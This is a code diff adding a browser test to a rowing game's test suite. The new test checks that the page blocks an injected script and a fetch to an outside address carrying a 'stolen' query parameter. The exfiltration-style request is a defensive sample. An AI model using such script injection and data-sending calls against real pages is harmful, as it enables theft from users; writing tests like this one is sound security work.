@@ -26,6 +26,18 @@ test('A1 A6: the demo rower plays a mission to the end, and progress survives a 
   expect(errors.filter(e => !/WebGL|GPU/i.test(e))).toEqual([])
 })
 
+test('the page refuses injected scripts and outside addresses', async ({ page }) => {
+  await begin(page)
+  const result = await page.evaluate(async () => {
+    const s = document.createElement('script')
+    s.textContent = 'window.injected = true'
+    document.head.append(s)
+    const sent = await fetch('https://example.com/?stolen=1').then(() => true, () => false)
+    return { ran: 'injected' in window, sent }
+  })
+  expect(result).toEqual({ ran: false, sent: false })
+})
+
 test('A2 A3 A4: a Bluetooth rower drives the boat, drops out, comes back, and is never written to', async ({ page }) => {
   await page.addInitScript(fakeBluetooth)
   await begin(page, 'Amal', '')
